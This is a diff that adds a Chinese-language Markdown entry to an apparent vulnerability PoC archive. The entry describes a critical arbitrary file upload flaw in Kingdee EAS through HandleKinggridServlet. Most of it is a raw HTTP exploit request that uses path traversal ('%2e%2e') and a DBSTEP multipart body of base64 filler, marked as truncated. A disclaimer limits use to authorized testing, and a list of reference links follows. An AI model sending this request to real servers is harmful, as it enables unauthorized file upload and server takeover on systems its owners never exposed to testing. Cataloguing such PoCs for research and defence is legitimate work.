@@ -1,0 +1,72 @@
+---
+title: 金蝶EAS HandleKinggridServlet 任意文件上传漏洞
+cve: ''
+severity: 严重
+type: 文件上传
+product: 金蝶EAS
+published: '2024-12-13'
+poc: Public
+language: http
+source: https://stack.chaitin.com/vuldb/detail/f67b20e0-32bc-4e5a-8a0c-fe0d5c062fe6
+biupoc_url: https://poc.biu.life/ti/-klf4lUrrmn8V_tY00zyvsbVOB4nGkm_LeYpqyFMuBHsDKkJaBJb_bAn-5WtaOKoWNeOdtim4DOvYjYgtPpe1hvFEckMTSI7lUgFVHRErKLleZ0
+references:
+- https://ddpoc.com/DVB-2024-7844.html
+- https://www.secevery.com/toBugInfo?id=1867583980868255746
+- https://www.ddpoc.com/DVB-2024-7844.html
+- https://github.com/zan8in/pocwiki/blob/main/%E9%87%91%E8%9D%B6OA-EAS%E7%B3%BB%E7%BB%9F_uploadLogo.action_%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E.md
+- https://www.cnblogs.com/spmonkey/p/17843406.html
+- https://github.com/Threekiii/Vulnerability-Wiki/blob/master/docs-base/docs/oa/%E9%87%91%E8%9D%B6OA-EAS%E7%B3%BB%E7%BB%9F-uploadLogo.action-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E.md
+- https://blog.csdn.net/qq_40550150/article/details/137101264
+- https://cn-sec.com/archives/3413737.html
+---
+
+# 金蝶EAS HandleKinggridServlet 任意文件上传漏洞
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/-klf4lUrrmn8V_tY00zyvsbVOB4nGkm_LeYpqyFMuBHsDKkJaBJb_bAn-5WtaOKoWNeOdtim4DOvYjYgtPpe1hvFEckMTSI7lUgFVHRErKLleZ0) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：严重
+- **漏洞类型**：文件上传
+- **影响产品**：金蝶EAS
+- **收录日期**：2024-12-13
+- **PoC 状态**：Public
+
+## 描述
+
+文件上传漏洞发生在应用程序允许用户上传文件的功能中，如果上传功能未能正确地验证和限制上传文件的类型和内容，攻击者可能利用此漏洞上传恶意文件，如包含可执行代码的脚本文件，从而在服务器上执行任意命令，控制或破坏系统。
+
+## PoC
+
+```http
+POST /easweb/logout/%2e%2e/HandleKinggridServlet HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+Accept-Encoding: gzip
+Accept-Language: zh-CN,zh;q=0.9
+Connection: keep-alive
+Content-Length: 32084
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundarycxkT8bV6WLIUzm2p; Charset=UTF-8
+Referer: http://[REDACTED]/portal/main.jsp
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.5060.53 Safari/537.36
+
+DBSTEP V3.0     11290                  0        20730           DBSTEP=REJTVEVQ
+a!@##$b=MTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIzMTIxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjMxMjEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyMzEyM...[已截断]
+```
+
+独立文件：[`pocs/2024/2024_金蝶eas-handlekinggridservlet-任意文件上传漏洞.http`](../../pocs/2024/2024_金蝶eas-handlekinggridservlet-任意文件上传漏洞.http)
+
+
+## 参考链接
+
+- 来源：https://stack.chaitin.com/vuldb/detail/f67b20e0-32bc-4e5a-8a0c-fe0d5c062fe6
+- https://ddpoc.com/DVB-2024-7844.html
+- https://www.secevery.com/toBugInfo?id=1867583980868255746
+- https://www.ddpoc.com/DVB-2024-7844.html
+- https://github.com/zan8in/pocwiki/blob/main/%E9%87%91%E8%9D%B6OA-EAS%E7%B3%BB%E7%BB%9F_uploadLogo.action_%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E.md
+- https://www.cnblogs.com/spmonkey/p/17843406.html
+- https://github.com/Threekiii/Vulnerability-Wiki/blob/master/docs-base/docs/oa/%E9%87%91%E8%9D%B6OA-EAS%E7%B3%BB%E7%BB%9F-uploadLogo.action-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E.md
+- https://blog.csdn.net/qq_40550150/article/details/137101264
+- https://cn-sec.com/archives/3413737.html
